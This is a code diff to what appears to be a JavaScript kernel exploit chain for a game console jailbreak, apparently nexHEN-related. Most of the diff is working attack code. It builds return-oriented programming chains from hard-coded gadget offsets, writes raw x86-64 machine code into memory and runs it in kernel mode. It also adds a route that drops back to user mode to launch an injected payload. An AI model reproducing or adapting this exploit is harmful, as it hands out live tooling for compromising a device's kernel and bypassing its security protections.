@@ -1342,7 +1342,7 @@ function run(){
                               }
                               ;
                               var gPopRdiK=base+0x155C26n, gPopRsiK=base+0x155E89n, gBzeroLoop=base+0x2BE216n, gDoretiK=base+0x1C4160n;
-                              var buildFire=function(KCH,label){
+                              var buildFire=function(KCH,label,retRip,retRsp){
                                 var SK=0x5ff8n, KS=0x6018n;
                                 var T=KS+BigInt(KCH.length*8);
                                 var ROP=[];
@@ -1362,8 +1362,10 @@ function run(){
                                 for(var tz=0n; tz<0x70n; tz+=8n) lw(T+tz,0n);
                                 lw(T+0x30n,0x1337c0den);
                                 lw(T+0x88n,0x003b003b00000000n);
-                                lw(T+0xa8n,mp+0x1700n+12n);
-                                lw(T+0xb0n,0x43n); lw(T+0xb8n,0x202n); lw(T+0xc0n,contAddr); lw(T+0xc8n,0x3bn);
+                                lw(T+0xa8n,(retRip!==undefined&&retRip!==null)?BigInt(retRip):(mp+0x1700n+12n));
+                                lw(T+0xb0n,0x43n); lw(T+0xb8n,0x202n);
+                                lw(T+0xc0n,(retRsp!==undefined&&retRsp!==null)?BigInt(retRsp):contAddr);
+                                lw(T+0xc8n,0x3bn);
                                 lw(P0+0x08n,F0); lw(P0+0x10n,0n); lw(P0+0x20n,0x1357246b00000002n); lw(P0+0x28n,0x100000n); lw(P0+0x38n,gPopRsp); lw(P0,0x4141414141414141n);
                                 lw(F0+0x18n,gPivot); lw(F0+0x08n,SK);
                                 ;
@@ -1684,23 +1686,51 @@ function run(){
                                                       ;
                                                       var q1=qReadDword(base+0x125db1n), q2=qReadDword(base+0x125dfbn), q3=qReadDword(base+0x125e09n), q4=qReadDword(base+0x125e8fn);
                                                       ;
-                                                      var mb=[];
-                                                      mb.push(0x48,0xb9); put64b(mb,S661); mb.push(0x48,0xb8); put64b(mb,w0); mb.push(0x48,0x89,0x01);
-                                                      mb.push(0x48,0xb9); put64b(mb,S661+8n); mb.push(0x48,0xb8); put64b(mb,origCall); mb.push(0x48,0x89,0x01);
-                                                      mb.push(0x48,0xb9); put64b(mb,S661+0x28n); mb.push(0x48,0xb8); put64b(mb,w28); mb.push(0x48,0x89,0x01);
-                                                      mb.push(0x48,0xb8); put64b(mb,TF(gEntryOff));
-                                                      mb.push(0x48,0x83,0xec,0x08,0xff,0xd0,0x48,0x83,0xc4,0x08,0x48,0xba); put64b(mb,PAY+0x102000n);
-                                                      mb.push(0x89,0x02,0x31,0xc0,0xc3);
-                                                      RW.setWindow(PAY);
-                                                      var mo=Number(PAY-RW.base)+0x101000;
-                                                      for(var mi=0;mi<mb.length;mi++) RW.view.setUint8(mo+mi,mb[mi]);
-                                                      ;
-                                                      plog("X1408S-K6","calling entry off=0x"+gEntryOff.toString(16)+" tf=0x"+TF(gEntryOff).toString(16));
-                                                      await new Promise(function(r){ setTimeout(r,60); });
-                                                      var mr=qCallStub(STUB661,PAY+0x101000n,0n,0n,0n,0n);
-                                                      RW.setWindow(PAY);
-                                                      var mval=RW.view.getUint32(Number(PAY-RW.base)+0x102000,true);
-                                                      plog("X1408S-K7","payload returned mval=0x"+mval.toString(16)+" mr="+mr);
+                                                      if(gIsGold){
+                                                        var mb=[];
+                                                        mb.push(0x48,0xb9); put64b(mb,S661); mb.push(0x48,0xb8); put64b(mb,w0); mb.push(0x48,0x89,0x01);
+                                                        mb.push(0x48,0xb9); put64b(mb,S661+8n); mb.push(0x48,0xb8); put64b(mb,origCall); mb.push(0x48,0x89,0x01);
+                                                        mb.push(0x48,0xb9); put64b(mb,S661+0x28n); mb.push(0x48,0xb8); put64b(mb,w28); mb.push(0x48,0x89,0x01);
+                                                        mb.push(0x48,0xb8); put64b(mb,TF(gEntryOff));
+                                                        mb.push(0x48,0x83,0xec,0x08,0xff,0xd0,0x48,0x83,0xc4,0x08,0x48,0xba); put64b(mb,PAY+0x102000n);
+                                                        mb.push(0x89,0x02,0x31,0xc0,0xc3);
+                                                        RW.setWindow(PAY);
+                                                        var mo=Number(PAY-RW.base)+0x101000;
+                                                        for(var mi=0;mi<mb.length;mi++) RW.view.setUint8(mo+mi,mb[mi]);
+                                                        ;
+                                                        plog("X1408S-K6","kernel call entry off=0x"+gEntryOff.toString(16)+" tf=0x"+TF(gEntryOff).toString(16));
+                                                        await new Promise(function(r){ setTimeout(r,60); });
+                                                        var mr=qCallStub(STUB661,PAY+0x101000n,0n,0n,0n,0n);
+                                                        RW.setWindow(PAY);
+                                                        var mval=RW.view.getUint32(Number(PAY-RW.base)+0x102000,true);
+                                                        plog("X1408S-K7","payload returned mval=0x"+mval.toString(16)+" mr="+mr);
+                                                      } else {
+                                                        // ps-payload-sdk raw payloads (nexHEN) are userland binaries: their _start
+                                                        // executes syscalls, so calling it from ring 0 panics the kernel.
+                                                        // Return to ring 3 at the payload entry via doreti with a fresh user stack.
+                                                        var USERSP=PAY+0x3E0000n, TRAMP=PAY+0x3F2000n;
+                                                        var closeStub=mp+BigInt(SYSOFF[6]);
+                                                        var tb=[];
+                                                        tb.push(0x48,0xc7,0xc7); tb.push(3,0,0,0);            // mov rdi, 3
+                                                        tb.push(0x48,0xb8); put64b(tb,closeStub);            // mov rax, closeStub
+                                                        tb.push(0xff,0xd0);                                  // call rax  (close fd 3 = fake file)
+                                                        tb.push(0x48,0xb8); put64b(tb,GP);                   // mov rax, GP
+                                                        tb.push(0xff,0xe0);                                  // jmp rax   (payload _start in ring 3)
+                                                        RW.setWindow(PAY);
+                                                        var pU=Number(PAY-RW.base);
+                                                        for(var ti=0; ti<tb.length; ti++) RW.view.setUint8(pU+0x3F2000+ti, tb[ti]);
+                                                        RW.view.setBigUint64(pU+0x3E0000,TRAMP,true);
+                                                        plog("X1408S-K6","userland launch entry=0x"+GP.toString(16)+" rsp=0x"+USERSP.toString(16)+" tramp=0x"+TRAMP.toString(16)+" close=0x"+closeStub.toString(16));
+                                                        await new Promise(function(r){ setTimeout(r,60); });
+                                                        var KUSER=[
+                                                          gPopRdiK, S661, 0n, gPopRaxK, w0, gStoreRax, 0n,
+                                                          gPopRdiK, S661+8n, 0n, gPopRaxK, origCall, gStoreRax, 0n,
+                                                          gPopRdiK, S661+0x28n, 0n, gPopRaxK, w28, gStoreRax, 0n,
+                                                          gDoretiK
+                                                        ];
+                                                        var mU=buildFire(KUSER,"KUSER",TRAMP,USERSP);
+                                                        plog("X1408S-K7","userland launch returned mU="+mU);
+                                                      }
                                                       ;
                                                     } else { ; }
                                                   } else { ; }
